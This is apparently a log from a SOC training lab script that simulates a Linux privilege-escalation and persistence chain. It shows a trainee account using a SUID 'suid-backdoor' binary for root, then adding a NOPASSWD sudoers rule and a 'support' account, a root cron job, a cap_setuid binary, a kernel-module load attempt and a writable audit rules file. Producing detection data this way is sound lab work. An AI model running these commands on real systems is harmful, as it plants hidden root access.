@@ -1,0 +1,55 @@
+==== lab-linux-04 (192.168.99.14) · 04-simuler-attaques.sh · 2027-01-01 04:39:15 WAT · session stagiaire (auid 1001) ====
+== Simulation d'une chaîne d'élévation et de persistance · 2027-01-01T03:39:15+00:00 ==
+  sujet    : uid=1001(stagiaire) gid=1001(stagiaire) groups=1001(stagiaire)
+  loginuid : 1001
+  hôte     : lab-linux-04 · Linux 5.15.0-203-generic
+
+-- 1. Tentative sudo directe (doit être refusée) --
+   sudo: a password is required
+   code retour = 1
+
+-- 2. Exécution du binaire SUID /opt/soc-tools/suid-backdoor --
+   binaire : -rwsr-xr-x root:root /opt/soc-tools/suid-backdoor
+   uid=1001(stagiaire) gid=1001(stagiaire) euid=0(root) groups=1001(stagiaire)
+   euid=0
+
+-- 3. Persistance et actions post-exploitation depuis le shell euid=0 --
+   + echo 'support ALL=(ALL) NOPASSWD: ALL'
+   + chmod 440 /etc/sudoers.d/90-support
+   + visudo -cf /etc/sudoers
+   /etc/sudoers: parsed OK
+   /etc/sudoers.d/90-support: parsed OK
+   /etc/sudoers.d/README: parsed OK
+   + useradd -m -s /bin/bash support
+   + tail -1 /etc/passwd
+   support:x:1002:1002::/home/support:/bin/bash
+   + echo '# maj soc'
+   + echo '* * * * * root id > /tmp/soc-cron-run.txt'
+   + chmod 644 /etc/cron.d/soc-update
+   + python3 -c 'import os; os.setuid(0); print("setuid -> uid", os.getuid(), "euid", os.geteuid())'
+   setuid -> uid 0 euid 0
+   + cp /usr/bin/id /opt/soc-tools/cap-id
+   + setcap cap_setuid+ep /opt/soc-tools/cap-id
+   + getcap /opt/soc-tools/cap-id
+   /opt/soc-tools/cap-id cap_setuid=ep
+   + printf not-a-module
+   + insmod /tmp/evil.ko
+   insmod: ERROR: could not insert module /tmp/evil.ko: Invalid module format
+   + true
+   + echo '# tentative de desactivation'
+   + setpriv --inh-caps=-all --bounding-set=-all /usr/bin/id
+   uid=1001(stagiaire) gid=1001(stagiaire) euid=0(root) groups=1001(stagiaire)
+   + set +x
+
+-- 4. Vérification de la persistance laissée sur la VM --
+   sudoers : support ALL=(ALL) NOPASSWD: ALL
+   compte  : uid=1002(support) gid=1002(support) groups=1002(support)
+   cron    : # maj soc * * * * * root id > /tmp/soc-cron-run.txt 
+   tamper  : -rw-rw-r-- root:stagiaire /etc/audit/rules.d/99-tamper.rules
+   cap-id  : /opt/soc-tools/cap-id cap_setuid=ep
+
+-- 5. Contrôle : support obtient root via la règle sudoers déposée --
+   uid=0(root) gid=0(root) groups=0(root)
+
+== Fin de la simulation · 2027-01-01T03:39:16+00:00 ==
+code=0
